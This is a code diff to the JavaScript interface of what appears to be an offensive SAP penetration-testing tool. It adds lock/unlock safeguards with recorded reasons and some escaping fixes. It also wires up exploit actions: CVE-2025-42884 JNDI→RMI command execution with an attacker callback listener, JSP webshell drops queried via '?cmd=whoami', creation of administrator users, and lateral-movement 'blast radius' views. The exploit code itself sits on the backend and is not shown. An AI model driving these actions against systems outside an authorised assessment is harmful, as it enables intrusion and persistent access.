+  // Issue #85 — toggle Lock vs Unlock by the derived lock state.
+  const _sccLock = document.getElementById('scc-ctx-lock');
+  const _sccUnlock = document.getElementById('scc-ctx-unlock');
+  if (_sccLock) _sccLock.style.display = (sn && sn.locked) ? 'none' : '';
+  if (_sccUnlock) _sccUnlock.style.display = (sn && sn.locked) ? '' : 'none';
+
   menu.classList.add('visible');
   // Position with viewport clamp
   const w = menu.offsetWidth || 280;
@@ -8373,6 +8793,25 @@ function hideHostControlCtxMenu() {
   if (el) el.classList.remove('visible');
 }
 
+function getHostControlSuggestedActions(hn, host) {
+  // Phase guidance for a Host Agent (#91).  The agent only becomes a
+  // lateral-pivot once it confers OS-exec (sapadm) or is pwned AND has
+  // co-located SAP systems linked; until then there is nothing to recommend
+  // (it is a discovered host service, not yet an attack step).
+  if (!hn) return [];
+  const confers = !!(hn.os_exec_capable || hn.pwned);
+  const colocated = (hn.linked_sids && hn.linked_sids.length)
+    ? hn.linked_sids : (hn.managed_sids || []);
+  const s = [];
+  if (confers && colocated.length) {
+    s.push({icon: '💥', label: 'Blast Radius (what falls)',
+            action: 'hostcontrol_blast_forward'});
+    s.push({icon: '🔗', label: 'Analyze Trust Chains',
+            action: 'hostcontrol_analyze_chains'});
+  }
+  return s.slice(0, 3);
+}
+
 function showHostControlCtxMenu(e, host) {
   e.preventDefault();
   e.stopPropagation();
@@ -8381,6 +8820,31 @@ function showHostControlCtxMenu(e, host) {
   selectedHcHost = host;
   const menu = document.getElementById('hostcontrol-ctx-menu');
   if (!menu) return;
+  // Issue #85 — show Lock OR Unlock, mirroring the SAP-node ctx-menu.
+  const _hn = (mapState.host_control_nodes || {})[host] || {};
+  const _lockItem = document.getElementById('hc-ctx-lock');
+  const _unlockItem = document.getElementById('hc-ctx-unlock');
+  if (_lockItem) _lockItem.style.display = _hn.locked ? 'none' : '';
+  if (_unlockItem) _unlockItem.style.display = _hn.locked ? '' : 'none';
+  // Suggested next actions (Phase-5 workflow guidance), mirroring the SCC
+  // menu: a .ctx-suggested block at the top + highlight the matching items.
+  let oldSugg = menu.querySelector('.ctx-suggested');
+  if (oldSugg) oldSugg.remove();
+  const suggestions = getHostControlSuggestedActions(_hn, host);
+  if (suggestions.length > 0) {
+    const suggDiv = document.createElement('div');
+    suggDiv.className = 'ctx-suggested';
+    suggDiv.innerHTML = '<div class="ctx-suggested-hdr">Suggested Next</div>'
+      + suggestions.map(s =>
+        `<div class="ctx-suggest-item" data-action="${s.action}">${s.icon} ${s.label}</div>`
+      ).join('');
+    menu.insertBefore(suggDiv, menu.firstChild);
+  }
+  menu.querySelectorAll('.ctx-item.ctx-highlighted').forEach(el => el.classList.remove('ctx-highlighted'));
+  const suggActions = new Set(suggestions.map(s => s.action));
+  menu.querySelectorAll('.ctx-item[data-action]').forEach(item => {
+    if (suggActions.has(item.getAttribute('data-action'))) item.classList.add('ctx-highlighted');
+  });
   menu.classList.add('visible');
   const w = menu.offsetWidth || 240;
   const h = menu.offsetHeight || 80;
@@ -8394,7 +8858,7 @@ function showHostControlCtxMenu(e, host) {
   const menu = document.getElementById('hostcontrol-ctx-menu');
   if (!menu) return;
   menu.addEventListener('click', function (e) {
-    const item = e.target.closest('.ctx-item[data-action]');
+    const item = e.target.closest('.ctx-item[data-action], .ctx-suggest-item[data-action]');
     if (!item || item.classList.contains('disabled')) return;
     const action = item.getAttribute('data-action');
     hideHostControlCtxMenu();
@@ -8402,6 +8866,39 @@ function showHostControlCtxMenu(e, host) {
     if (!host) return;
     if (action === 'hostcontrol_details') {
       showHostControlDetail(host);
+    } else if (action === 'hostcontrol_blast_forward') {
+      // Owning the Host Agent (OS-exec as sapadm) owns every co-located SAP
+      // box — flood what falls, anchored on the HOSTCTL:<host> sentinel the
+      // trust graph walks (#91).
+      floodBlastRadius('HOSTCTL:' + host, 'forward');
+    } else if (action === 'hostcontrol_analyze_chains') {
+      analyzeChains();
+    } else if (action === 'lock_host') {
+      // Issue #85 — host-scoped lock on the Host Agent's box (covers every
+      // co-located SAP system too).  Reason optional at lock time.
+      const reason = prompt(
+        'Lock this HOST (Host Agent + every co-located SAP system) —\n'
+        + 'exclude it from all further automated contact.\nOptional reason:',
+        '');
+      if (reason === null) return;
+      api('POST', `hostcontrol/${encodeURIComponent(host)}/lock`, { reason })
+        .then(r => {
+          if (r && r.message) showToast('&#128274; ' + escHtml(r.message));
+        });
+    } else if (action === 'unlock_host') {
+      // Issue #85 — unlock REQUIRES a recorded reason (traceability).
+      const reason = prompt(
+        'Unlock this HOST — this RE-ARMS live testing against the Host Agent\n'
+        + 'and co-located systems.\nRecorded reason (REQUIRED):', '');
+      if (reason === null) return;
+      if (!reason.trim()) {
+        showToast('&#9888; Unlock cancelled — a reason is required.');
+        return;
+      }
+      api('POST', `hostcontrol/${encodeURIComponent(host)}/unlock`, { reason })
+        .then(r => {
+          if (r && r.ok) showToast('&#128275; Host unlocked — live testing re-armed.');
+        });
     }
   });
 })();
@@ -8424,6 +8921,7 @@ function showHostControlDetail(host, opts) {
   panel.innerHTML = `
     <span class="close-btn" onclick="_closeDetailPanel()">&times;</span>
     <h3>&#9881; SAP(Host)Control &mdash; ${escHtml(host)}</h3>
+    ${renderPhaseProgress(getHostControlPhaseProgress(hn))}
     <div class="detail-section">
       <div class="detail-row"><span class="detail-key">Host</span><span class="detail-val">${escHtml(hn.host || host)}</span></div>
       <div class="detail-row"><span class="detail-key">SAPHostControl</span><span class="detail-val">${escHtml(ports)}</span></div>
@@ -8431,6 +8929,7 @@ function showHostControlDetail(host, opts) {
       <div class="detail-row"><span class="detail-key">Discovered via</span><span class="detail-val">${escHtml(hn.fingerprint_source || '?')}</span></div>
       <div class="detail-row"><span class="detail-key">OS-exec (sapadm)</span><span class="detail-val">${hn.os_exec_capable ? '<span style="color:#f0883e">Yes &mdash; /SAPHostControl.CGI</span>' : 'Not confirmed'}</span></div>
       <div class="detail-row"><span class="detail-key">Pwned</span><span class="detail-val">${hn.pwned ? '<span style="color:#f0883e">&#9889; YES</span>' : 'No'}</span></div>
+      <div class="detail-row"><span class="detail-key">Locked</span><span class="detail-val">${hn.locked ? '<span style="color:#f0b429">&#128274; YES' + (hn.lock_auto ? ' (auto)' : '') + (hn.lock_reason ? ' &mdash; ' + escHtml(hn.lock_reason) : '') + '</span>' : 'No'}</span></div>
     </div>
     <div class="detail-section">
       <h4>Manages (co-located SAP systems)</h4>
@@ -8461,9 +8960,36 @@ document.getElementById('scc-ctx-menu').addEventListener('click', function(e) {
     case 'scc_extract_keystore':  sccExtractKeystore(host); break;
     case 'scc_download_hashes':  sccDownloadHashes(host); break;
     case 'scc_analyse_pp':        sccAnalysePP(host); break;
+    case 'scc_lock':              sccLockHost(host); break;
+    case 'scc_unlock':            sccUnlockHost(host); break;
     case 'scc_delete':            sccRemoveFromMap(host); break;
   }
 });
+
+function sccLockHost(host) {
+  // Issue #85 — host-scoped lock on the Cloud Connector's box (covers every
+  // co-located SAP system too).  Reason optional at lock time.
+  const reason = prompt(
+    'Lock this Cloud Connector (and every co-located SAP system) —\n'
+    + 'exclude it from all further automated contact.\nOptional reason:', '');
+  if (reason === null) return;
+  api('POST', `scc/${encodeURIComponent(host)}/lock`, { reason })
+    .then(r => { if (r && r.message) showToast('&#128274; ' + escHtml(r.message)); });
+}
+
+function sccUnlockHost(host) {
+  // Issue #85 — unlock REQUIRES a recorded reason (traceability).
+  const reason = prompt(
+    'Unlock this Cloud Connector — this RE-ARMS live testing.\n'
+    + 'Recorded reason (REQUIRED):', '');
+  if (reason === null) return;
+  if (!reason.trim()) {
+    showToast('&#9888; Unlock cancelled — a reason is required.');
+    return;
+  }
+  api('POST', `scc/${encodeURIComponent(host)}/unlock`, { reason })
+    .then(r => { if (r && r.ok) showToast('&#128275; Cloud Connector unlocked — live testing re-armed.'); });
+}
 
 async function sccRemoveFromMap(host) {
   if (!confirm('Remove SCC ' + host + ' from the map? (Local-only; will reappear on next scan if still present.)')) return;
@@ -8512,6 +9038,7 @@ function showBTPCtxMenu(e, uuid) {
   hideMapCtxMenu();
   hideTMSCtxMenu();
   hideDBCONCtxMenu();
+  hideHostControlCtxMenu();
   selectedBtpUuid = uuid;
   const menu = document.getElementById('btp-ctx-menu');
   // Disable copy items when the underlying field is empty so the
@@ -8528,6 +9055,11 @@ function showBTPCtxMenu(e, uuid) {
   const linkedCount = (bn.destinations || [])
     .filter(d => d && d.linked_target_sid).length;
   setEnabled('btp_highlight_links', linkedCount > 0);
+  // Issue #85 — toggle Lock vs Unlock by the derived lock state.
+  const _btpLock = document.getElementById('btp-ctx-lock');
+  const _btpUnlock = document.getElementById('btp-ctx-unlock');
+  if (_btpLock) _btpLock.style.display = bn.locked ? 'none' : '';
+  if (_btpUnlock) _btpUnlock.style.display = bn.locked ? '' : 'none';
   menu.classList.add('visible');
   const w = menu.offsetWidth || 280;
   const h = menu.offsetHeight || 200;
@@ -8574,6 +9106,12 @@ document.getElementById('btp-ctx-menu').addEventListener('click', function(e) {
       break;
     case 'btp_copy_region':
       _copyToClipboard(bn.region || '', 'region');
+      break;
+    case 'btp_lock':
+      btpLockSubaccount(uuid);
+      break;
+    case 'btp_unlock':
+      btpUnlockSubaccount(uuid);
       break;
     case 'btp_remove':
       btpRemoveFromMap(uuid);
@@ -8709,7 +9247,7 @@ function showBtpMintViaCertModal(uuid) {
           <label style="font-size:11px;color:#8b949e;display:flex;align-items:center;gap:6px">
             <span>BTP client_id</span>
             <span title="From cf service-key &lt;name&gt; &lt;keyname&gt; | jq .credentials.uaa.clientid — typical shape sb-&lt;uuid&gt;!b&lt;N&gt;|destination-xsappname!b&lt;M&gt;" style="color:#58a6ff;cursor:help">&#9432;</span>
-            <button type="button" id="btpc-autodetect-btn" onclick="autoDetectBtpClientId('${escHtml(uuid)}')" style="margin-left:auto;background:#238636;color:#fff;border:0;padding:2px 10px;border-radius:3px;cursor:pointer;font-size:10px">
+            <button type="button" id="btpc-autodetect-btn" onclick="autoDetectBtpClientId('${escJsq(uuid)}')" style="margin-left:auto;background:#238636;color:#fff;border:0;padding:2px 10px;border-radius:3px;cursor:pointer;font-size:10px">
               &#128269; Auto-detect from ABAP captures
             </button>
           </label>
@@ -8743,7 +9281,7 @@ function showBtpMintViaCertModal(uuid) {
 
         <div style="display:flex;justify-content:flex-end;gap:8px">
           <button onclick="this.closest('.modal-overlay').remove()" style="background:transparent;color:#c9d1d9;border:1px solid #30363d;padding:6px 14px;border-radius:4px;cursor:pointer">Cancel</button>
-          <button id="btpc-mint-btn" onclick="doBtpMintViaCert('${escHtml(uuid)}')" style="background:#1f6feb;color:#fff;border:0;padding:6px 14px;border-radius:4px;cursor:pointer">Mint Token</button>
+          <button id="btpc-mint-btn" onclick="doBtpMintViaCert('${escJsq(uuid)}')" style="background:#1f6feb;color:#fff;border:0;padding:6px 14px;border-radius:4px;cursor:pointer">Mint Token</button>
         </div>
 
         <div id="btpc-result" style="margin-top:12px;font-size:12px;font-family:monospace;color:#8b949e;white-space:pre-wrap"></div>
@@ -9147,6 +9685,33 @@ async function btpRemoveFromMap(uuid) {
   } catch (e) { showToast('BTP delete error: ' + e, 'error'); }
 }
 
+function btpLockSubaccount(uuid) {
+  // Issue #85 — UUID-keyed lock: exclude this subaccount from all further
+  // automated region-API contact (destination / credential pulls).  Reason
+  // optional at lock time.
+  const reason = prompt(
+    'Lock this BTP subaccount — exclude it from all further automated\n'
+    + 'region-API contact (destination / credential pulls).\nOptional reason:',
+    '');
+  if (reason === null) return;
+  api('POST', `btp/subaccount/${encodeURIComponent(uuid)}/lock`, { reason })
+    .then(r => { if (r && r.message) showToast('&#128274; ' + escHtml(r.message)); });
+}
+
+function btpUnlockSubaccount(uuid) {
+  // Issue #85 — unlock REQUIRES a recorded reason (traceability).
+  const reason = prompt(
+    'Unlock this BTP subaccount — this RE-ARMS region-API contact.\n'
+    + 'Recorded reason (REQUIRED):', '');
+  if (reason === null) return;
+  if (!reason.trim()) {
+    showToast('&#9888; Unlock cancelled — a reason is required.');
+    return;
+  }
+  api('POST', `btp/subaccount/${encodeURIComponent(uuid)}/unlock`, { reason })
+    .then(r => { if (r && r.ok) showToast('&#128275; BTP subaccount unlocked — region-API contact re-armed.'); });
+}
+
 function _copyToClipboard(text, label) {
   if (!text) { showToast('Nothing to copy', 'info'); return; }
   try {
@@ -9297,6 +9862,33 @@ async function ctxAction(action) {
   switch (action) {
     case 'details': showDetails(sid); break;
     case 'findings': showFindings(sid); break;
+    case 'lock_host': {
+      // Issue #85 — lock this host (host-scoped).  Reason is optional at
+      // lock time; the backend warns (does NOT block, never auto-cleans) if
+      // SAPMAP-planted artifacts remain on the host.
+      const reason = prompt(
+        'Lock this HOST — exclude it from all further automated contact.\n'
+        + 'Optional reason:', '');
+      if (reason === null) break;  // cancelled
+      const r = await api('POST', `node/${sid}/lock`, { reason });
+      if (r && r.warning) showToast('&#9888; ' + escHtml(r.warning));
+      else if (r && r.message) showToast('&#128274; ' + escHtml(r.message));
+      break;
+    }
+    case 'unlock_host': {
+      // Issue #85 — unlock REQUIRES a recorded reason (traceability).
+      const reason = prompt(
+        'Unlock this HOST — this RE-ARMS live testing against it.\n'
+        + 'Recorded reason (REQUIRED):', '');
+      if (reason === null) break;
+      if (!reason.trim()) {
+        showToast('&#9888; Unlock cancelled — a reason is required.');
+        break;
+      }
+      const r = await api('POST', `node/${sid}/unlock`, { reason });
+      if (r && r.ok) showToast('&#128275; Host unlocked — live testing re-armed.');
+      break;
+    }
     case 'blast_radius_forward': floodBlastRadius(sid, 'forward'); break;
     case 'blast_radius_inverse': floodBlastRadius(sid, 'inverse'); break;
     case 'credentials': showCredModal(sid); break;
@@ -9309,6 +9901,8 @@ async function ctxAction(action) {
       await api('POST', `node/${sid}/check_ms`); break;
     case 'check_cve_31324':
       await api('POST', `node/${sid}/check_cve_2025_31324`); break;
+    case 'check_cve_42884':
+      await api('POST', `node/${sid}/check_cve_2025_42884`); break;
     case 'check_cve_58240':
       await api('POST', `node/${sid}/check_cve_2026_58240`); break;
     case 'exploit_cve_58240_register': {
@@ -9361,6 +9955,7 @@ async function ctxAction(action) {
       if (isA || isJ) jobs.push(api('POST', `node/${sid}/check_ms`));
       if (isA) jobs.push(api('POST', `node/${sid}/check_cve_2026_58240`));
       if (isJ) jobs.push(api('POST', `node/${sid}/check_cve_2025_31324`));
+      if (isJ) jobs.push(api('POST', `node/${sid}/check_cve_2025_42884`));
       if (isJ) jobs.push(api('POST', `node/${sid}/check_cve_2020_6287`));
       if (isA || isJ || nn.is_web_dispatcher) jobs.push(api('POST', `node/${sid}/check_cve_2022_22536`));
       await Promise.allSettled(jobs);
@@ -9564,20 +10159,27 @@ async function ctxAction(action) {
       const g = prompt('Add to group (blank = Administrators):', 'Administrators');
       const n = (mapState.nodes || {})[sid];
       const hasCve = n && n.cve_2025_31324_vulnerable;
+      const hasCve42884b = n && n.cve_2025_42884_vulnerable;
       const hasRecon = n && n.cve_2020_6287_vulnerable;
       const hasGw  = n && n.gw_vulnerable;
       let method = 'auto';
       const paths = [];
-      if (hasCve)   paths.push('"cve" (CVE-2025-31324)');
-      if (hasRecon) paths.push('"recon" (CVE-2020-6287 RECON)');
-      if (hasGw)    paths.push('"gw" (RFC Gateway SAPXPG)');
+      if (hasCve)       paths.push('"cve" (CVE-2025-31324)');
+      if (hasCve42884b) paths.push('"42884" (CVE-2025-42884 EP PCM JNDI)');
+      if (hasRecon)     paths.push('"recon" (CVE-2020-6287 RECON)');
+      if (hasGw)        paths.push('"gw" (RFC Gateway SAPXPG)');
       if (paths.length > 1) {
         const m = prompt('Method — ' + paths.join(', ') +
                           '.\nLeave "auto" to let SAPMAP pick the best:', 'auto');
         if (m === null) break;
-        if (/^cve/i.test(m) && !/recon/i.test(m)) method = 'cve_31324';
+        if (/42884/.test(m)) method = 'cve_42884';
+        else if (/^cve/i.test(m) && !/recon/i.test(m)) method = 'cve_31324';
         else if (/^recon/i.test(m)) method = 'recon';
         else if (/^gw/i.test(m)) method = 'gw';
+      } else if (paths.length === 1 && hasCve42884b && !hasCve && !hasRecon && !hasGw) {
+        // 42884 is the only Java-user path available — pick it explicitly
+        // (auto does not include 42884).
+        method = 'cve_42884';
       }
       await api('POST', `node/${sid}/create_user_java`, {
         username: u.trim(),
@@ -9601,6 +10203,71 @@ async function ctxAction(action) {
               'Or use the OS Command Terminal with method ' +
               '"CVE-2025-31324 (Java unauth)" for an interactive console with ' +
               'captured stdout.');
+      } else {
+        alert('Drop failed: ' + ((r && r.error) || 'unknown error'));
+      }
+      break;
+    }
+    case 'exploit_cve_42884_rce': {
+      const n = (mapState.nodes || {})[sid];
+      if (!n || !n.cve_2025_42884_vulnerable) {
+        alert('CVE-2025-42884 is not confirmed on this node — run ' +
+              '"Check CVE-2025-42884" first.');
+        break;
+      }
+      const hasShell = n && (n.cve_2025_31324_shells || []).length > 0;
+      const cmd = prompt(
+        'Exploit CVE-2025-42884 — Run OS Command (JNDI→RMI RCE)\n\n' +
+        'Runs as <sid>adm via a one-shot JRMP gadget delivery.\n' +
+        (hasShell
+          ? 'A webshell is dropped — output will be captured.\n\n'
+          : 'No webshell dropped yet — this is a BLIND fire (no stdout). ' +
+            'Use "Drop JSP Webshell (CVE-2025-42884)" first for captured ' +
+            'output.\n\n') +
+        'OS command (Windows: a plain command like "whoami" is fine):',
+        'whoami');
+      if (cmd === null || !cmd.trim()) break;
+      const lh = prompt(
+        'Attacker JRMP listener host — the IP the TARGET dials back to ' +
+        '(must be reachable FROM the target).\n\nLeave blank to auto-detect / ' +
+        'use the node’s 10KBLAZE Attacker IP override:', localIp || '');
+      if (lh === null) break;
+      const lp = prompt('JRMP listener port:', '1099');
+      if (lp === null) break;
+      const r = await api('POST', `node/${sid}/exploit_cve_2025_42884`, {
+        mode: 'command',
+        command: cmd.trim(),
+        listener_host: (lh || '').trim(),
+        listener_port: parseInt(lp, 10) || 1099,
+      });
+      if (r && r.success) {
+        const out = (r.output || []).join('\n');
+        alert('CVE-2025-42884 RCE fired.\n' +
+              (r.gadget_sent ? 'Gadget DELIVERED (target dialed back: ' +
+                 (r.connect_backs || []).join(', ') + ').\n' : '') +
+              (out ? '\nOutput:\n' + out : '\n' + (r.note || '')));
+      } else {
+        alert('RCE failed: ' + ((r && (r.error || r.note)) ||
+              'unknown error'));
+      }
+      break;
+    }
+    case 'exploit_cve_42884_drop': {
+      if (!confirm('Drop a JSP webshell via CVE-2025-42884?\n\n' +
+                    'One blind JNDI→RMI fire writes a tiny JSP under ' +
+                    '/irj/<name>.jsp (Windows target), then verifies it. ' +
+                    'Afterwards the OS Terminal / File Browser / Create-User ' +
+                    'get captured output.  Remember to remove the file when ' +
+                    'done.')) break;
+      const r = await api('POST', `node/${sid}/exploit_cve_2025_42884`,
+                          { mode: 'dropshell' });
+      if (r && r.success) {
+        alert('Shell dropped at:\n' + r.shell_url +
+              '\n\nDirect URL example — append ?cmd=<command>:\n' +
+              r.shell_url + '?cmd=whoami\n\n' +
+              'Or use the OS Command Terminal with method ' +
+              '"CVE-2025-42884 (Java EP PCM JNDI)" for an interactive console ' +
+              'with captured stdout.');
       } else {
         alert('Drop failed: ' + ((r && r.error) || 'unknown error'));
       }
@@ -11008,7 +11675,7 @@ function showConnInfo(e, connIdx) {
         // Inconclusive — offer canary + surface the probe error.
         const canaryBtn = (conn.rfc_user) ? (
           `<button class="btn" style="margin-left:8px;font-size:11px;padding:3px 10px;background:#d29922;color:#0d1117;font-weight:600" `
-          + `onclick="runCanaryCreate('${escHtml(conn.source_sid)}','${escHtml(conn.destination_name)}')" `
+          + `onclick="runCanaryCreate('${escJsq(conn.source_sid)}','${escJsq(conn.destination_name)}')" `
           + `title="Layer 4 — creates + immediately deletes a canary user. Leaves an audit trail.">`
           + `&rarr; Verify by canary</button>`
         ) : '';
@@ -11060,7 +11727,7 @@ function showConnInfo(e, connIdx) {
       const canCanary = conn.logon_successful && conn.rfc_user;
       const canaryBtn = canCanary ? (
         `<button class="btn" style="margin-left:8px;font-size:10px;padding:2px 8px" `
-        + `onclick="runCanaryCreate('${escHtml(conn.source_sid)}','${escHtml(conn.destination_name)}')" `
+        + `onclick="runCanaryCreate('${escJsq(conn.source_sid)}','${escJsq(conn.destination_name)}')" `
         + `title="Layer 4 — creates + immediately deletes a canary user. Leaves an audit trail.">`
         + `Verify by canary</button>`
       ) : '';
@@ -11100,7 +11767,7 @@ function showConnInfo(e, connIdx) {
     })() : ''}
     ${(isHttp && conn.soap_rfc_verified && !conn.has_sap_all) ? `<div class="info-section" style="color:#8b949e;font-size:11px">Create Remote User will attempt BAPI_USER_CREATE1 + SAP_ALL via SOAP-RFC. The user's authorization for these BAPIs (S_USER_GRP, S_USER_PRO) is checked at click time.</div>` : ''}
     <div style="text-align:right;margin-top:8px;display:flex;gap:6px;justify-content:flex-end;flex-wrap:wrap">
-      ${conn.os_exec_verified ? `<button class="btn" style="background:#c0392b;color:#fff;font-weight:600" onclick="openOSExecuteModal('${escHtml(conn.source_sid)}','${escHtml(conn.destination_name)}')">&#9889; OS Command (via ${conn.os_exec_channel === 'ctcws' ? 'CTCWebService' : 'SAPControl'})</button>` : ''}
+      ${conn.os_exec_verified ? `<button class="btn" style="background:#c0392b;color:#fff;font-weight:600" onclick="openOSExecuteModal('${escJsq(conn.source_sid)}','${escJsq(conn.destination_name)}')">&#9889; OS Command (via ${conn.os_exec_channel === 'ctcws' ? 'CTCWebService' : 'SAPControl'})</button>` : ''}
       ${(() => {
         // Create Remote User (Java UME) — delegates to the target's
         // existing create_user_java endpoint, which handles the JSP
@@ -11139,12 +11806,12 @@ function showConnInfo(e, connIdx) {
           show = isJavaTgt && (canCve || canRecon || canGw);
         }
         if (!show) return '';
-        const argSrc = escHtml(conn.source_sid);
-        const argDest = escHtml(conn.destination_name);
+        const argSrc = escJsq(conn.source_sid);
+        const argDest = escJsq(conn.destination_name);
         const label = canSapctl
           ? 'Create Java User (via OSExecute)'
           : 'Create Remote User (Java UME)';
-        return `<button class="btn" style="background:#b33;color:#fff" onclick="createUserOnJavaTarget('${escHtml(conn.target_sid)}','${argSrc}','${argDest}')">${label}</button>`;
+        return `<button class="btn" style="background:#b33;color:#fff" onclick="createUserOnJavaTarget('${escJsq(conn.target_sid)}','${argSrc}','${argDest}')">${label}</button>`;
       })()}
       ${(() => {
         // Create Remote User calls BAPI_USER_CREATE1 — an ABAP-side
@@ -11175,15 +11842,15 @@ function showConnInfo(e, connIdx) {
           if (st.indexOf('BTP') !== -1) return '';
           if (st.indexOf('JAVA') !== -1 && st.indexOf('ABAP') === -1) return '';
         }
-        return `<button class="btn" style="background:#b33;color:#fff" onclick="createUserOnTarget('${escHtml(conn.source_sid)}','${escHtml(conn.destination_name)}','${escHtml(conn.target_sid)}')">Create Remote User</button>`;
+        return `<button class="btn" style="background:#b33;color:#fff" onclick="createUserOnTarget('${escJsq(conn.source_sid)}','${escJsq(conn.destination_name)}','${escJsq(conn.target_sid)}')">Create Remote User</button>`;
       })()}
       ${isTypeT ? '' :
-        `<button class="btn" onclick="testConnection('${escHtml(conn.source_sid)}','${escHtml(conn.destination_name)}',${connIdx})">Test Connection</button>`}
+        `<button class="btn" onclick="testConnection('${escJsq(conn.source_sid)}','${escJsq(conn.destination_name)}',${connIdx})">Test Connection</button>`}
       ${conn.http_auth_type === 'X509' ? `
         <button class="btn"
                 style="background:#8b3aad;color:#fff"
                 title="Kernel-proxied HTTP over this cert-authenticated destination.  The SAP kernel does mutual TLS with the STRUST PSE; the operator never touches the private key.  BTP-shaped targets get automatic subaccount-destination enumeration on top."
-                onclick="probeCertDest('${escHtml(conn.source_sid)}','${escHtml(conn.destination_name)}')">
+                onclick="probeCertDest('${escJsq(conn.source_sid)}','${escJsq(conn.destination_name)}')">
           &#128272; Probe Cert-Auth
         </button>` : ''}
       <button class="btn" onclick="document.getElementById('info-panel').classList.remove('visible')">Close</button>
@@ -11643,6 +12310,42 @@ function getBTPPhaseProgress(bn) {
   }));
 }
 
+function getHostControlPhaseProgress(hn) {
+  // 5-phase view aligned with the SAP / SCC / BTP bars (#91):
+  //   Scan    — Host Agent fingerprinted (reachable / version / source)
+  //   Vulns   — version-based CVE bucketing produced any hit
+  //   Exploit — OS-exec as sapadm confirmed, or the agent is pwned
+  //   Extract — credentials / secrets harvested off the host
+  //   Move    — a co-located SAP system has been compromised via this host
+  if (!hn) return [];
+  const scanned = !!(hn.reachable || hn.version || hn.fingerprint_source);
+  const vulnsChecked = !!((hn.cves_confirmed || []).length
+                          || (hn.cves_suspected || []).length
+                          || (hn.cve_details || []).length);
+  const exploited = !!(hn.os_exec_capable || hn.pwned);
+  // Extract keys ONLY on concrete captured credentials — NOT on hn.findings.
+  // Every Host Agent carries auto-attached recon/ATT&CK findings from the
+  // moment it is discovered (_attach_hostcontrol_attack_findings), so a
+  // findings-based gate lit the Extract pip green on a bare fresh scan.
+  // This mirrors the SAP / SCC / BTP bars, which all gate Extract on real
+  // extraction artifacts (secstore entries, keystore, cleartext secrets).
+  const extracted = !!((hn.credentials || []).length);
+  const colocated = (hn.linked_sids && hn.linked_sids.length)
+    ? hn.linked_sids : (hn.managed_sids || []);
+  const moved = colocated.some(s => {
+    const tgt = (mapState.nodes || {})[((s || '') + '').toUpperCase()]
+             || (mapState.nodes || {})[s];
+    return tgt && tgt.pwned;
+  });
+  const flags = [scanned, vulnsChecked, exploited, extracted, moved];
+  let activeIdx = flags.findIndex(f => !f);
+  if (activeIdx === -1) activeIdx = flags.length;
+  const labels = ['Scan', 'Vulns', 'Exploit', 'Extract', 'Move'];
+  return labels.map((label, i) => ({
+    label, done: flags[i], active: i === activeIdx,
+  }));
+}
+
 function renderPhaseProgress(phases) {
   if (!phases || !phases.length) return '';
   const parts = ['<div class="phase-progress" title="Assessment phase — filled = done, ring = next step">'];
@@ -11700,6 +12403,7 @@ function showDetails(sid, opts) {
       <div class="detail-row"><span class="detail-key">SAP Release</span><span class="detail-val">${escHtml(n.sap_release)}</span></div>
       <div class="detail-row"><span class="detail-key">Production</span><span class="detail-val">${n.is_production ? '<span style="color:#f85149">YES</span>' : 'No'}</span></div>
       <div class="detail-row"><span class="detail-key">Pwned</span><span class="detail-val">${n.pwned ? '<span style="color:#f0883e">&#9889; YES</span>' : 'No'}</span></div>
+      <div class="detail-row"><span class="detail-key">Locked</span><span class="detail-val">${n.locked ? `<span style="color:#f0b429">&#128274; YES${n.lock_auto ? ' (auto)' : ''}</span>${n.lock_reason ? ' — ' + escHtml(n.lock_reason) : ''}` : 'No'}</span></div>
       ${(() => {
         // Password-spray hits (issue #69, PR5-de-gate).  Group by
         // authority tier so the operator sees at a glance whether
@@ -11724,9 +12428,9 @@ function showDetails(sid, opts) {
         const users = hits.map(h => `${escHtml(h.user || '?')}/${escHtml(h.client || '?')}`).join(', ');
         return `<div class="detail-row"><span class="detail-key">Spray hits</span><span class="detail-val">${seg.join(' &middot; ')}<br><span style="font-size:11px;color:#8b949e">${escHtml(users)}</span></span></div>`;
       })()}
-      <div class="detail-row"><span class="detail-key">GW Vulnerable</span><span class="detail-val">${n.gw_vulnerable ? `<span style="color:#f85149">YES — SAPXPG</span>${!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escHtml(n.sid)}';ctxAction('create_user_gw')">Exploit →</span>` : ''}` : 'No'}</span></div>
+      <div class="detail-row"><span class="detail-key">GW Vulnerable</span><span class="detail-val">${n.gw_vulnerable ? `<span style="color:#f85149">YES — SAPXPG</span>${!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escJsq(n.sid)}';ctxAction('create_user_gw')">Exploit →</span>` : ''}` : 'No'}</span></div>
       <div class="detail-row"><span class="detail-key">MS Vulnerable</span><span class="detail-val">${
-        n.ms_vulnerable ? `<span style="color:#f85149">YES — betrusted (port ${n.ms_port})</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escHtml(n.sid)}';ctxAction('create_user_betrusted')">Exploit →</span>` : '')
+        n.ms_vulnerable ? `<span style="color:#f85149">YES — betrusted (port ${n.ms_port})</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escJsq(n.sid)}';ctxAction('create_user_betrusted')">Exploit →</span>` : '')
         : n.ms_acl_protected ? `<span style="color:#d29922">ACL protected (port ${n.ms_port})</span>`
         : n.ms_port ? `<span style="color:#3fb950">Port ${n.ms_port} open</span>`
         : 'Not checked'
@@ -11734,7 +12438,7 @@ function showDetails(sid, opts) {
       ${(n.system_type || '').toUpperCase().indexOf('JAVA') !== -1 ? `
       <div class="detail-row"><span class="detail-key">CVE-2025-31324</span><span class="detail-val">${
         n.cve_2025_31324_vulnerable
-          ? `<span style="color:#f85149">YES — metadatauploader RCE (port ${n.cve_2025_31324_port}${n.cve_2025_31324_https ? ' HTTPS' : ''})</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escHtml(n.sid)}';ctxAction('exploit_cve_31324_drop')">Exploit →</span>` : '')
+          ? `<span style="color:#f85149">YES — metadatauploader RCE (port ${n.cve_2025_31324_port}${n.cve_2025_31324_https ? ' HTTPS' : ''})</span>` + (!n.pwned ? `<span class="detail-action-btn" onclick="selectedNodeSid='${escJsq(n.sid)}';ctxAction('exploit_cve_31324_drop')">Exploit →</span>` : '')
           : n.cve_2025_31324_checked
             ? `<span style="color:#3fb950">Not vulnerable</span><span style="color:#8b949e"> · ${escHtml(n.cve_2025_31324_evidence || '')}</span>`
             : 'Not checked'
@@ -11742,9 +12446,17 @@ function showDetails(sid, opts) {
           ? ` · <span style="color:#f0883e">${(n.cve_2025_31324_shells || []).length} JSP shell(s) dropped</span>`
           : ''}</span></div>` : ''}
